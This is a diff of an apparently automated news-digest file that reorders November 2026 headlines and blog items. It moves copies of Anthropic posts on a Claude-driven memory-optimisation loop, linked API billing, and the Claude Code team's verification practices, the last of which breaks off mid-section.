 2026-11-18 · OpenAI Blog
 
@@ -141641,14 +140243,23 @@ Only a continuous approach to risk monitoring and improvement will do, the NAO a
 ### [How Sumitomo Life’s leaders helped teams adopt ChatGPT Enterprise](https://openai.com/business/customer-stories/sumitomo-life)
 2026-11-18 · OpenAI Blog
 
+### [Blades Brown Wins World Wide Technology Championship](https://news.google.com/rss/articles/CBMimgFBVV95cUxPanZqMU1CSzY0RE1yM2FXbzB1Yy1hYjkwbE5lVk1tNG5aWUZaTlNkVDVPMXU2WXZxTkZ0SHFqbVNWOGoyUWYyem03Yktsdkt5UThObjc3TVJJSllCaXhVVGM0VE9nN2dNOWRfM3F2TTUtVU5JQmh0cXYzaEFCOF9uOXdsM2RzamNKT3NER3J6Rk5HSDk0TnRGTFF3?oc=5)
+2026-11-18 · Google News: WWT · WWT
+
+### [11 Red Team & Adversary Emulation Services: The 2026 Buyer’s Verdict Guide](https://news.google.com/rss/articles/CBMiY0FVX3lxTFBIS0IyWjY2MGxIZzk0blpld2xrbk10eTgzRWhmM2ZWemg1c19WSDBPX3ZMRVQ0WWRsSTlpRmp2TnB5TTBMRE5pR1c4YzZQakpFT1c2cXIzTkdraUJWWGRhc0Zqd9IBaEFVX3lxTE9qTG1pZFJPeUE3OC1jQzJHRmd3djc4WVVncXN4WTB5cnFoNWZlZGpPbm5PN1AxLVpHcEN3RVN4d3BfdGJnbXVROTFkX1ZUa29ieFRpSk1TWE55eWhOZm9kY21fRFRsN2lB?oc=5)
+2026-11-18 · Google News: NCC Group · NCC Group
+
+### [Mississippi Senator-elect Colom urges Nike to gift all US valedictorians](https://news.google.com/rss/articles/CBMiogFBVV95cUxOSlBMaFJsa25KanA2UEZaU04yRWhsdUJwNmh5UENoNllIRjlsMEFzenBCX182OHhWWDAzbnFFSUlKWm1zemVoejh0S3NYUWVmNDFJLUVMOUxQSUEwYVdUaERLOURsNjRPMVZ1aDRDS2xJbVN1REtTTk1YTHozbDFnNmJ5NkZRSmhKc3lSdU5tVGVkMnBzamhtU3psUUxxdHlQN3c?oc=5)
+2026-11-18 · Google News: SonicWall · SonicWall
+
 ### [Accenture (ACN) Joins 40 Plus Organizations In AI Transparency Initiative](https://news.google.com/rss/articles/CBMilgFBVV95cUxPWFMzalRNNzNxZ3pvMi1rejJFUnZQLUNvQUpaZTZlT2lEOWxZT2doRVpBLXRvTll3UUM2d3o3SDduR19HOVRJM21MbTJyOXJFbERMRk1vc09SSFNMTUpraHRIU2E2U2hlVmRELWFOakU5SDhOQUs4Z2k3YU1jWmJ2bG1oQy04cGNNcHRueEVmaWFOeFNWY0E?oc=5)
 2026-11-18 · Google News: Accenture · Accenture
 
-### [Booz Allen Hamilton beats out five to win $46M Navy DUSN(M) ITD IT Support Services task](https://news.google.com/rss/articles/CBMirwFBVV95cUxPVXhwRWpXTXJfdzhlekhtY0FPcnF6N3NOcUlSODg4c0lGcHBmZXpPUVowTjNWT1owc093MHA2akpOQngtTmdWS00zZUVoT25SNmFNNHVMYmdXV1pCcUFuX0V3dUxDZV9IWFppbXVkb1Q0Z1dUdVdLejdVdWp3TlJiZ0NCb0RMVDdpcWlDemU3bVppS1gwNHBYMGJlcGQyelMxem14UlRrUFd3RWNaSnI0?oc=5)
-2026-11-18 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
 ### [AI governance: managing AI costs and usage](https://news.google.com/rss/articles/CBMijgFBVV95cUxOQk1XQjlvZXhkOXlXSlc2RVdNZkhtLXkzVzRielpaNVlDS05qdUNFZmV6NzkyOEt4dmpUdENXTXBpZjEyN3ZqbUtmRjd4dTVVZ0J2T1Z4T044dDNKdUktWHpramtTWHlpZzJYaHoxeUd3R0pDbEFjdUJTYlpFNV84RklQdFB3V1EyU0RhNnl3?oc=5)
 2026-11-18 · Google News: EY · EY
+
+### [Booz Allen Hamilton beats out five to win $46M Navy DUSN(M) ITD IT Support Services task](https://news.google.com/rss/articles/CBMirwFBVV95cUxPVXhwRWpXTXJfdzhlekhtY0FPcnF6N3NOcUlSODg4c0lGcHBmZXpPUVowTjNWT1owc093MHA2akpOQngtTmdWS00zZUVoT25SNmFNNHVMYmdXV1pCcUFuX0V3dUxDZV9IWFppbXVkb1Q0Z1dUdVdLejdVdWp3TlJiZ0NCb0RMVDdpcWlDemU3bVppS1gwNHBYMGJlcGQyelMxem14UlRrUFd3RWNaSnI0?oc=5)
+2026-11-18 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Managing frontier AI risk: From training to deployment](https://openai.com/index/managing-frontier-ai-risk)
 2026-11-18 · OpenAI Blog
@@ -142179,11 +140790,11 @@ This blog is for boards of organisations that monitor their systems for cyber th
 ### [Black Hat India 2026 Makes a Landmark Debut in Bengaluru, Bringing the Global Cybersecurity Community to India](https://news.google.com/rss/articles/CBMi_AFBVV95cUxNUzZsanYydG9ORFhrMkR2Y00zY2VyUTJaTWk5NFZ5VXdQc3J5Rlp3bTNGNjItNkMwU2x6TFctdWNzY3dUQzhpVGFVYmF1WVlNeGVzSHV4RXFtX2pwLUtQWmo2VGxxZnB0dW84TWduOU5Vb1lRc3FQa1J5UjJxNFFjR2ItdmgtZ0tqVGQ0R1I3WjJiOUJUTTdSN3VBM0FHbXhLWmEyTGNucDB1NGYtSG9ZZ2YxWTZaa3Qtd0NWb09oQk1lNGczb214eFpBcTlNSVYyUldIYU9aN3o5UEY3ZU5LalM3aGNjQ2E4YW10WTdBZG5MOFdtTy1wdnlTeko?oc=5)
 2026-11-17 · Google News: Kudelski Security · Kudelski Security
 
-### [Microsoft Makes Windows More Secure With New Kernel Protection and Faster Updates](https://news.google.com/rss/articles/CBMirAFBVV95cUxNSDcxNzBheC14Y01mOFE2dzZsRDRGT3JMX2xmb2QxczRhOG8yck0xSWt2SkR0WUZiYjlIZk9pSnEyZzhUNUdJWU5aT3lVWFVhRC1BT3J4Z3M0MWJmVkxqdUFjZ1lwN3lrSXVZWXVUV2F4WTFKVWloUXdqa3NKVFhIVHNxcWl2TzE5blpxaEdjdl9QN2JMY3F0QzdXYVlvYlZ2WWl0bWtlUm9DN09I?oc=5)
-2026-11-17 · Google News: Trellix · Trellix
-
 ### [Cybersecurity experts share tips to prepare for major technology outages](https://news.google.com/rss/articles/CBMingFBVV95cUxOMTh0bzIteWZkQmJSQWNEMlFLZzlxOTA0aE8ySFVIRl9BNXVPOHB4SEdKZnVUOF9KcjBSTDlGemlEVDFKd2VSVDByYVU0X2lJdThPNWdFTG1mOXhWbHJQZXNTUWprdnZmWHExcVQ1VGlFWEF3WHRfMXNYSWdaN1UwWGg3bk9QUTdrYk9Hcmt1QmQ4OEtITTU2VEl6MFlkUQ?oc=5)
 2026-11-17 · Google News: Optiv · Optiv
+
+### [Microsoft Makes Windows More Secure With New Kernel Protection and Faster Updates](https://news.google.com/rss/articles/CBMirAFBVV95cUxNSDcxNzBheC14Y01mOFE2dzZsRDRGT3JMX2xmb2QxczRhOG8yck0xSWt2SkR0WUZiYjlIZk9pSnEyZzhUNUdJWU5aT3lVWFVhRC1BT3J4Z3M0MWJmVkxqdUFjZ1lwN3lrSXVZWXVUV2F4WTFKVWloUXdqa3NKVFhIVHNxcWl2TzE5blpxaEdjdl9QN2JMY3F0QzdXYVlvYlZ2WWl0bWtlUm9DN09I?oc=5)
+2026-11-17 · Google News: Trellix · Trellix
 
 ### [Tanium Honors Top Global Partners for Growth and Innovation at Converge 2026](https://news.google.com/rss/articles/CBMinwFBVV95cUxQVXRxWTZpSlg5ZkJhWE1Pc2lmRUh1X2VGc0tjUEpIVV8zNDN6N09SN2hVTkZvQmVnX0Q3TDZmenE3RUJUV3laQmVPazZtNVBETEJRbHBDS0RVV2ttdEY1RHlGZnhFMWRrdFlqaEp6LTVDbjFzN3lIYUJPYU1DZFJhUkhVd0pfNnRSM2txd2hmQjA3RUhMb3NlOFRFRXoySzA?oc=5)
 2026-11-17 · Google News: WWT · WWT
@@ -142196,6 +140807,90 @@ This blog is for boards of organisations that monitor their systems for cyber th
 
 ### [PwC awarded $47M HUD GNMA Securitized Transaction Financial Advisor support task](https://news.google.com/rss/articles/CBMipwFBVV95cUxQSDVJUk10azBrRHdNM3Yza2dpUlpWbnVRRExfdzloTXBwWmQ5RlU1RVJkdU5mMkF4bjlyTTJaT0trWmpmYWxraDMxTkdad0tWRzE2SDRCSVdLTUI2aEU3aUdPMzd0SmNQbWZtYjFKaFkxcndSYnk2am9NZ092NGI5cVVZNk1SVGlLRGU4MU5kbHhfck5TT2pTQ1NvU1cyWno3eG52VEJVZw?oc=5)
 2026-11-17 · Google News: PwC · PwC
+
+### [Using a "chaos loop" to harden the Claude Docs launch: 60 server errors across billions of requests](https://claude.dev/blog/chaos-loop-claude-docs-launch/)
+2026-11-17 · Claude Blog · Anthropic
+
+> For us, the outcome was a service that could handle launch
+
+MAKING THE SERVICE LEGIBLE TO CLAUDE
+
+My colleague Felix Rieseberg recently wrote a tutorial on being more ambitious with models. His main idea is to raise the "altitude" you prompt Claude at: ask for the outcome you want, not the individual task.
+
+So instead of asking Claude to fix individual crashes, you ask it to make your app crash-free. (Our own apps aren't all the way there yet, but this is how we're making real progress.) To work at that altitude, though, you have to set up your code so Claude can pull crash reports on its own and run a harness that reproduces each crash and checks the fix.
+
+For us, the outcome was a service that could handle launch. To get there, we did two things to make the service as legible to Claude as we could:
+
+A diagnostic loop. Claude read the telemetry on every iteration and added whatever it thought was missing.
+
+Legible technology choices. We picked a runtime and dependencies so any number Claude measured traced back to code we wrote.
+
+A diagnostic loop
+
+Every iteration, Claude read the telemetry and added whatever it thought was missing. Writing telemetry by hand is tedious, so in practice most telemetry would go in after something broke. Now Claude just writes it as it goes.
+
+Memory is the best example.
+
+Early in the harness run, one large doc was using about 3 GB on its pod (not a fun number to see). Claude’s first stab at fixing it was to shrink one of our caches so our server would evict docs sooner. The next harness run showed the memory was actually in a separate cache inside one of our dependencies, so Claude dropped the change.
+
+From there Claude kept narrowing it down with finer-grained memory profiling. Eventually it found that every keystroke was copying the doc into several different data structures, adding a few MB each time. Claude switched those structures to copy-on-write, so they now share one reference instead of each holding its own copy.
+
+After about three days of iterating, that doc topped out around 180 MB, and our estimate of what we’d need for launch dropped from more than 500 memory-optimized pods to about 50.
+
+Legible technology choices
+
+We were picky about the service’s runtime and dependencies. We wanted any number Claude measured to trace back to code we wrote.
+
+This is because our models hill climb best with a clean signal. We expected a garbage collector to add noise, because memory and latency shift on the collector’s schedule.
+
+Two choices helped the most.
+
+We wrote the service in Rust. With no garbage collector, all of a doc’s memory sits in structures we defined, so when it grew, Claude could point to the one responsible, change it, and see whether memory came down on the next iteration. We have great Go tooling at Anthropic too, and we didn’t bake off the two languages, so this is our experience with Rust. What I did appreciate, coming from past work in Go, was how little I had to think about memory sticking around after my code was done with it.
+
+We also kept dependencies to a minimum. Every library brings data structures we didn’t write and can’t easily account for. For the few we really needed, we vendored the code so we could read and measure it ourselves.
+
+Rust is hard for people to write, and a few years ago that would have weighed heavily on the choice. Claude writes it and most other languages fine, so that matters a lot less now.
+
+### [Linked billing on the Claude Platform](https://claude.com/resources/articles/linked-billing-on-claude-platform)
+2026-11-17 · Claude Blog · Anthropic
+
+> With linked billing, platforms can: Launch faster
+
+Today we're introducing linked billing on the Claude Platform in beta. Third-party platforms, such as coding agents and workflow automation tools, can let their end customers pay for Claude API usage without sharing an API key. End customers keep their existing Anthropic billing and set their own spend limits, and platforms get a simpler, more secure way to offer Claude.
+
+A more secure alternative to sharing API keys
+
+Paying for Claude API usage on a third-party platform usually means sharing an API key, which works like a password: anyone who has the key can make requests billed to the customer, so the platform has to keep it safe.With linked billing, customers link their Claude Platform organization instead, and usage is billed directly to it. No API key changes hands, so platforms have no customer keys to store, encrypt or rotate, and customers’ API keys never leave their organization.
+
+Platforms can see usage for each linked customer. Customers approve each linked platform, set a spend limit, and can unlink at any time.
+
+Platforms can offer Claude to customers without building the billing
+
+Linked billing gives platforms a new way to offer Claude to their customers. Platforms send requests, and Anthropic bills the end customers directly. With linked billing, platforms can:
+
+Launch faster. Anthropic hosts the approval flow and the billing, so there’s no metering or invoicing to build.
+
+Understand usage by customer. Get each linked customer’s request count, token usage and models used in Console, or programmatically with the Usage and Cost Analytics API (beta).
+
+Choose who pays. Decide on each request whether the platform or the end customer pays, so platforms can pass Claude API costs to customers or cover some features themselves by product or instance.
+
+Customers get more visibility and control
+
+Customers can easily link to platforms using Anthropic’s hosted flow. They can then draw down from their existing Anthropic commitment, or pay as they go. With linked billing, customers can also:
+
+Link once for the whole organization. A Console user with an Owner, Admin, or Billing role approves the link, so it works the same for individual developers and large teams.
+
+Set limits for each platform. Customers can set a monthly spend limit for each platform, or a default that applies to each one.
+
+See where API spend goes. Console shows spend for each linked platform.
+
+Unlink at any time. Customers can unlink directly from Console.
+
+Requests run in the platform’s organization, so settings in the customer’s organization, such as IP allowlists, encryption keys, and data retention, don’t apply.Platforms that support linked billing today include Asana, ClickHouse, Factory, Gumloop, Harness, Higgsfield AI, Kilo Code, Linear, Major, Mintlify, Omni, OpenArt, Niteshift, Railway, Ramp, Runlayer, Tessera, Tines, and Warp.
+
+Getting started
+
+Linked billing is available today in beta on the Claude Platform. Third-party platforms can add support by creating an app in Console and following the steps in the docs. Claude Platform customers can link their organization from any supported platform, and find platforms that offer linked billing on Claude Marketplace.
 
 ### [Claude solves two open problems in the physics of black holes](https://www.anthropic.com/research/claude-black-hole-physics)
 2026-11-17 · Anthropic Research · Anthropic
@@ -142323,90 +141018,6 @@ Conclusion
 These two results show Claude doing two very different kinds of research. The first is a known calculation that physicists had set aside for two decades, because the work was too long and error-prone to complete by hand. The second required a new idea: spotting a pattern others had missed and bringing in a mathematical tool from another area of physics. Both were carried out largely autonomously. Neither result settles the question of quantum gravity, or even comes close to doing so, but each pushes physics forward in a longstanding area of research.
 
 Read the black hole phase transition paper here, and the modular bootstrap paper here.
-
-### [Using a "chaos loop" to harden the Claude Docs launch: 60 server errors across billions of requests](https://claude.dev/blog/chaos-loop-claude-docs-launch/)
-2026-11-17 · Claude Blog · Anthropic
-
-> For us, the outcome was a service that could handle launch
-
-MAKING THE SERVICE LEGIBLE TO CLAUDE
-
-My colleague Felix Rieseberg recently wrote a tutorial on being more ambitious with models. His main idea is to raise the "altitude" you prompt Claude at: ask for the outcome you want, not the individual task.
-
-So instead of asking Claude to fix individual crashes, you ask it to make your app crash-free. (Our own apps aren't all the way there yet, but this is how we're making real progress.) To work at that altitude, though, you have to set up your code so Claude can pull crash reports on its own and run a harness that reproduces each crash and checks the fix.
-
-For us, the outcome was a service that could handle launch. To get there, we did two things to make the service as legible to Claude as we could:
-
-A diagnostic loop. Claude read the telemetry on every iteration and added whatever it thought was missing.
-
-Legible technology choices. We picked a runtime and dependencies so any number Claude measured traced back to code we wrote.
-
-A diagnostic loop
-
-Every iteration, Claude read the telemetry and added whatever it thought was missing. Writing telemetry by hand is tedious, so in practice most telemetry would go in after something broke. Now Claude just writes it as it goes.
-
-Memory is the best example.
-
-Early in the harness run, one large doc was using about 3 GB on its pod (not a fun number to see). Claude’s first stab at fixing it was to shrink one of our caches so our server would evict docs sooner. The next harness run showed the memory was actually in a separate cache inside one of our dependencies, so Claude dropped the change.
-
-From there Claude kept narrowing it down with finer-grained memory profiling. Eventually it found that every keystroke was copying the doc into several different data structures, adding a few MB each time. Claude switched those structures to copy-on-write, so they now share one reference instead of each holding its own copy.
-
-After about three days of iterating, that doc topped out around 180 MB, and our estimate of what we’d need for launch dropped from more than 500 memory-optimized pods to about 50.
-
-Legible technology choices
-
-We were picky about the service’s runtime and dependencies. We wanted any number Claude measured to trace back to code we wrote.
-
-This is because our models hill climb best with a clean signal. We expected a garbage collector to add noise, because memory and latency shift on the collector’s schedule.
-
-Two choices helped the most.
-
-We wrote the service in Rust. With no garbage collector, all of a doc’s memory sits in structures we defined, so when it grew, Claude could point to the one responsible, change it, and see whether memory came down on the next iteration. We have great Go tooling at Anthropic too, and we didn’t bake off the two languages, so this is our experience with Rust. What I did appreciate, coming from past work in Go, was how little I had to think about memory sticking around after my code was done with it.
-
-We also kept dependencies to a minimum. Every library brings data structures we didn’t write and can’t easily account for. For the few we really needed, we vendored the code so we could read and measure it ourselves.
-
-Rust is hard for people to write, and a few years ago that would have weighed heavily on the choice. Claude writes it and most other languages fine, so that matters a lot less now.
-
-### [Linked billing on the Claude Platform](https://claude.com/resources/articles/linked-billing-on-claude-platform)
-2026-11-17 · Claude Blog · Anthropic
-
-> With linked billing, platforms can: Launch faster
-
-Today we're introducing linked billing on the Claude Platform in beta. Third-party platforms, such as coding agents and workflow automation tools, can let their end customers pay for Claude API usage without sharing an API key. End customers keep their existing Anthropic billing and set their own spend limits, and platforms get a simpler, more secure way to offer Claude.
-
-A more secure alternative to sharing API keys
-
-Paying for Claude API usage on a third-party platform usually means sharing an API key, which works like a password: anyone who has the key can make requests billed to the customer, so the platform has to keep it safe.With linked billing, customers link their Claude Platform organization instead, and usage is billed directly to it. No API key changes hands, so platforms have no customer keys to store, encrypt or rotate, and customers’ API keys never leave their organization.
-
-Platforms can see usage for each linked customer. Customers approve each linked platform, set a spend limit, and can unlink at any time.
-
-Platforms can offer Claude to customers without building the billing
-
-Linked billing gives platforms a new way to offer Claude to their customers. Platforms send requests, and Anthropic bills the end customers directly. With linked billing, platforms can:
-
-Launch faster. Anthropic hosts the approval flow and the billing, so there’s no metering or invoicing to build.
-
-Understand usage by customer. Get each linked customer’s request count, token usage and models used in Console, or programmatically with the Usage and Cost Analytics API (beta).
-
-Choose who pays. Decide on each request whether the platform or the end customer pays, so platforms can pass Claude API costs to customers or cover some features themselves by product or instance.
-
-Customers get more visibility and control
-
-Customers can easily link to platforms using Anthropic’s hosted flow. They can then draw down from their existing Anthropic commitment, or pay as they go. With linked billing, customers can also:
-
-Link once for the whole organization. A Console user with an Owner, Admin, or Billing role approves the link, so it works the same for individual developers and large teams.
-
-Set limits for each platform. Customers can set a monthly spend limit for each platform, or a default that applies to each one.
-
-See where API spend goes. Console shows spend for each linked platform.
-
-Unlink at any time. Customers can unlink directly from Console.
-
-Requests run in the platform’s organization, so settings in the customer’s organization, such as IP allowlists, encryption keys, and data retention, don’t apply.Platforms that support linked billing today include Asana, ClickHouse, Factory, Gumloop, Harness, Higgsfield AI, Kilo Code, Linear, Major, Mintlify, Omni, OpenArt, Niteshift, Railway, Ramp, Runlayer, Tessera, Tines, and Warp.
-
-Getting started
-
-Linked billing is available today in beta on the Claude Platform. Third-party platforms can add support by creating an app in Console and following the steps in the docs. Claude Platform customers can link their organization from any supported platform, and find platforms that offer linked billing on Claude Marketplace.
 
 ### [Astra for Law leads in legal intelligence](https://openai.com/index/astra-law-6-2)
 2026-11-17 · OpenAI Blog
@@ -142704,17 +141315,14 @@ The group said it would still track whether bugs were fixed, but that fix status
 ### [How Revolut raises ambition without lowering the bar](https://openai.com/business/customer-stories/revolut)
 2026-11-16 · OpenAI Blog
 
-### [10 Companies Hiring Solutions Architects](https://news.google.com/rss/articles/CBMidEFVX3lxTE10NW5tMWZ2TmlWbE1kTG1EMVN6TU5pTi0yY28wQ3pIdkVPS01kVy1XOEVVZkdpRmZ1dXU5ZmQ0UW82UURPdEJ4cDlxcDNEOUNmUlpUVnVGSWw2QllxSUt3b0dvcjdwVWFVLU5xNDMxMFE1Zzdx?oc=5)
-2026-11-16 · Google News: BCG Platinion · BCG Platinion
+### [Our first phase of embedded assessments](https://openai.com/index/our-first-phase-of-embedded-assessments)
+2026-11-16 · OpenAI Blog
 
 ### [C Spire Wins Cisco’s 2026 Service Provider Partner of the Year Award for the USA Central Area](https://news.google.com/rss/articles/CBMijAFBVV95cUxPa3dzX3dRT2poZ2JZS29mRmlpNVI1Tm1kcHQ5V2pFM2JoY21WV3pPaDE3OUo4V2hsMklfUkk1akdBTW5keFRpRFk4Wk5OVHJ0d01OQWRnWVNaUkx2NEkxOG5VbkhWNVY0eUdvbmxodWlkVTFqbEN4bGw2NWtrdFRncG1XM24wX3RCM2h5Sg?oc=5)
 2026-11-16 · Google News: WWT · Microsoft Security
 
 ### [From cybersecurity to governance, enterprises aren’t dealing with AI risk](https://news.google.com/rss/articles/CBMiogFBVV95cUxQbjBCR1Z3d3hXMENlY19JNFlMYTNhQ2x4WjdSQ0UxWUNGdVpoRVdxOVUzU0t5ZlpfcGt5U2plNTA1bEI2MHJadzZsRGM0Qmo2ZE15TnJXbjZyQTA5MGVOeFpvQkZFZjZHT1dRaFFMRUlvRzZwTkFhNHNxWTZFcjVJSURhUEJsZWxvbjhnTVoyOWE5Y2VMaUl4NU5oMHI1a29rZkE?oc=5)
 2026-11-16 · Google News: NCC Group · NCC Group
-
-### [Our first phase of embedded assessments](https://openai.com/index/our-first-phase-of-embedded-assessments)
-2026-11-16 · OpenAI Blog
 
 ### [Region needs common AI rules to power trade, Deloitte says ahead of Apec](https://news.google.com/rss/articles/CBMitwFBVV95cUxPajd0QWtZbGRBbjZ1UjI4QlN0VUFkQjB5V2lMUnptazRpZ2VPbkFWcE5CY2FnUEhCM1hsVXh6TE4tQW9aZ0J3RkJjbjRES2ZVeGJ5MnlENFFTbzc1dUxlaGhMN2VablRuemZRWnhnSFRhOHVEMVpycU9FMWliVlZidV9RNXhGUUNRNkY3TGE1c2QxMDN2U3pxcXRjeWtacVF1N3ZCbHVVaWZWSFlCSmZaRjBUbk03QVXSAbcBQVVfeXFMUENoTjl4aGkzTWJQTUlMeFFfTWJPaDE0cEsyR2JsZF93VTBVT3pQajNZazFwOFE0QkxrX2JTdlh5M2Z2NENYMXBDQk5uWHFHZ2ZCUFNZTktvd3ZpeWc5WVZ4U1N0WGF6cGhlQnp1dzhVU1FjTnFHNXk1Yk5KQzc2dGdfUm9XRlpwX3Y1LV9tZ3dxTW02TUI0NXpJdk5sZ0J0aUZlaVNUY0gyeE5SR2Y3SHUyZWdvRE04?oc=5)
 2026-11-16 · Google News: Deloitte · Deloitte
@@ -142734,89 +141342,6 @@ Email is just one of those utilities like power or water where you always expect
 
 ### [Advancing computer-use agents for healthcare teams](https://openai.com/index/advancing-computer-use-for-healthcare-teams)
 2026-11-16 · OpenAI Blog
-
-### [How the Claude Code team thinks about verification](https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/)
-2026-11-16 · Claude Blog · Anthropic
-
-> Claude reads the diff and checks only the items whose trigger matches–usually 3 to 10–so nobody has to memorize past outages
-
-HOW THE CLAUDE CODE TEAM THINKS ABOUT VERIFICATION
-
-We have previously written about how code review works at Anthropic, but this article aims to go deeper on how we verify our work.
-
-Verification means running the change
-
-Running the app end to end matters more than tests. You wouldn't ship an iOS change without trying it in a simulator, and the same goes for Claude.
-
-Claude can test the whole app the way a human or QA engineer would. Ask it to use the Claude Chrome extension for web changes, an iOS or Android MCP for mobile, computer use for desktop, or to run the service locally for backend work.
-
-To codify how to start the simulator or run your app, create a skill called verify. Put it in a .claude/skills/ folder in your repo, as close to the relevant code as you can, and add as many as you need. Claude knows to use the verify skill before committing changes.
-
-Then invest in making your verify skill fast and reliable. Ask Claude to iterate on it and stress test it. It's your smoke test harness, so you want it rock solid.
-
-When you give Claude a way to smoke test its changes end to end, you get much better results. You'll see it iterate and catch real mistakes faster, the way a human would. This is how we test nearly all changes at Anthropic.
-
-Failing tests require human attention
-
-Nobody can read every change, so we use failures as one way to decide what needs a person. Claude runs the checks and tries to fix anything that fails. If a check is still failing after three rounds, Claude stops and brings in a human.
-
-Code owners write their own checks
-
-The people who own the code write the checks for it, and refine them until they flag what the owner would flag. When a check pulls in a reviewer, it should say why, so they don't have to work it out from the diff.
-
-Reliability checks trigger on the diff
-
-We maintain a reliability checklist with 39 items, each with a trigger that can be read from a diff, a check, and the incidents or PRs behind it. One is “--resume loads old transcripts.” When session storage or message types change, we ask whether a new field loads safely, since older transcripts won’t have it.
-
-Claude reads the diff and checks only the items whose trigger matches–usually 3 to 10–so nobody has to memorize past outages.
-
-One reviewer, multiple rounds
-
-We don't try to improve reviews by stacking on more reviewers. Adding a second, more expensive, reviewer on top of the primary one is often a worse approach than tuning the primary. Instead, we have a REVIEW.md that says what the reviewer should pay attention to for this code.
-
-We also think review and verification rounds should build on each other. We point each pass at context from earlier rounds and past failures rather than re-checking everything from scratch. It’s cheaper and finds more.
-
-Changes can't modify their own checks
-
-If a change can modify the check that judges it, the check is broken. Code Review reads the REVIEW.md file from the base or default branch, never from the pull request's changes. The Claude Code team ensures the rules that gate changes are on a branch that the change can't modify.
-
-The Claude Code team also reserves reviews for commits. If someone's pushing while the review is happening, then the review result is no longer useful. A passing review on an out-of-date commit means nothing.
-
-The team also runs cheap checks first. If an agent pushes before testing locally, it has spent shared review and CI time when it could have caught the bug itself. On our team, Claude runs the tests, build, and linter before opening a pull request. You can enforce this with a hook that runs the tests when Claude finishes, or a /goal of a passing test suite.
-
-Start a new gate in observe mode
-
-In our own repos, we stamp each commit with how it was verified. The stamp even includes "none" so we can query for commits that weren't verified.
-
-We've also created a commit gate that can block a commit if the session did not contain /code-review or /verify. We've set it up with off, observe, and enforce modes.
-
-Observe mode will log what would have been blocked, so that we can review any false positives and ensure no one is impacted.
-
-Enforce mode will block the commit. Any commit can carry an explanation in its message as to why it didn't get verified. If commits have been blocked twice in the session, the next one will be allowed through so Claude doesn't get stuck – Claude Code isn't perfect.
-
-Test your checks on what actually matters
-
-The Claude Code team also regularly reviews the reviewers. We track how many merged changes were reverted, how many changes a maintainer rejected before merging, and a size-matched subset of changes that have stayed clean.
-
-This can also be done with a formal evaluation. In our code review post, we described how the Code Review team has set up an evaluation based on previous incidents and reverts. They recreate the repo to the state at the time of review for each example, and provide a one-sentence answer key to what the bug was. Only findings that correctly describe the bug in question get points. They use merged and stable changes as a control to prevent over-flagging. Their tuning set is split out from the fixed test set they use to evaluate their system.
-
-They also evaluated the recall rate for raw findings, post-verification, and final review separately. This lets them see if the system is losing bugs it had already found. Any evaluation that treats all these as one end-to-end score won't capture this nuance.
-
-In addition to validity, the other dimension we care about is how important it is to make the change. A good reviewer will catch most things that are technically correct, but people care about whether a given bug is a must-fix, a should-fix, or a nit.
-
-Code Review has this exact idea, and it will tag things as Important, Nit or Pre-existing. The "pre-existing" tag means that the reviewer shouldn't hold the author responsible for something that was already a bug.
-
-Finally, the Claude Code team tunes recall up to the point where the next improvement would be overfitting to the eval rather than actually catching bugs.
-
-Turn misses into rules
-
-In the Claude Code repo, we have two methods of turning missed cases into rules. The first is extracting patterns in human code review comments and PR reverts to identify common issues. These must occur in at least two PRs and be identifiable from a diff to be considered a potential rule. Three agents will try to disprove them, and they will be reviewed and approved by a human in a PR.
-
-The second method is replaying three bug finders against a PR that is associated with a known incident. If at least two find the bug, it's a detectable bug. If the bug is missed on a small diff, this is a gap that is worth turning into a rule in REVIEW.md.
-
-Flaky tests get the same treatment. Claude can't skip them, add sleeps or retry until they pass. If it can't find the root cause, it deletes the test and writes down why.
-
-Rules need cleaning up too. Test suites, verification steps and .md files only grow if you let them, so we tidy them up on a routine.
 
 ### [Making open models work for long-horizon agentic workloads](https://ollama.com/blog/open-models-long-horizon-agents)
 2026-11-16 · Ollama Blog
@@ -142938,6 +141463,89 @@ On the engine side, every turn goes back to the node that has the session cached
 None of that is visible to the person using the agent; they just see it stay fast at turn ninety. But it only works if both sides do their part. A harness can keep the prompt perfectly stable and still lose the cache if the engine sends turn 7 to the wrong machine. An engine can route perfectly and still lose it if the harness changes the first line every turn.
 
 Read more about building agents and open models on Parth’s blog and the Together AI blog.
+
+### [How the Claude Code team thinks about verification](https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/)
+2026-11-16 · Claude Blog · Anthropic
+
+> Claude reads the diff and checks only the items whose trigger matches–usually 3 to 10–so nobody has to memorize past outages
+
+HOW THE CLAUDE CODE TEAM THINKS ABOUT VERIFICATION
+
+We have previously written about how code review works at Anthropic, but this article aims to go deeper on how we verify our work.
+
+Verification means running the change
+
+Running the app end to end matters more than tests. You wouldn't ship an iOS change without trying it in a simulator, and the same goes for Claude.
+
+Claude can test the whole app the way a human or QA engineer would. Ask it to use the Claude Chrome extension for web changes, an iOS or Android MCP for mobile, computer use for desktop, or to run the service locally for backend work.
+
+To codify how to start the simulator or run your app, create a skill called verify. Put it in a .claude/skills/ folder in your repo, as close to the relevant code as you can, and add as many as you need. Claude knows to use the verify skill before committing changes.
+
+Then invest in making your verify skill fast and reliable. Ask Claude to iterate on it and stress test it. It's your smoke test harness, so you want it rock solid.
+
+When you give Claude a way to smoke test its changes end to end, you get much better results. You'll see it iterate and catch real mistakes faster, the way a human would. This is how we test nearly all changes at Anthropic.
+
+Failing tests require human attention
+
+Nobody can read every change, so we use failures as one way to decide what needs a person. Claude runs the checks and tries to fix anything that fails. If a check is still failing after three rounds, Claude stops and brings in a human.
+
+Code owners write their own checks
+
+The people who own the code write the checks for it, and refine them until they flag what the owner would flag. When a check pulls in a reviewer, it should say why, so they don't have to work it out from the diff.
+
+Reliability checks trigger on the diff
+
+We maintain a reliability checklist with 39 items, each with a trigger that can be read from a diff, a check, and the incidents or PRs behind it. One is “--resume loads old transcripts.” When session storage or message types change, we ask whether a new field loads safely, since older transcripts won’t have it.
+
+Claude reads the diff and checks only the items whose trigger matches–usually 3 to 10–so nobody has to memorize past outages.
+
+One reviewer, multiple rounds
+
+We don't try to improve reviews by stacking on more reviewers. Adding a second, more expensive, reviewer on top of the primary one is often a worse approach than tuning the primary. Instead, we have a REVIEW.md that says what the reviewer should pay attention to for this code.
+
+We also think review and verification rounds should build on each other. We point each pass at context from earlier rounds and past failures rather than re-checking everything from scratch. It’s cheaper and finds more.
+
+Changes can't modify their own checks
+
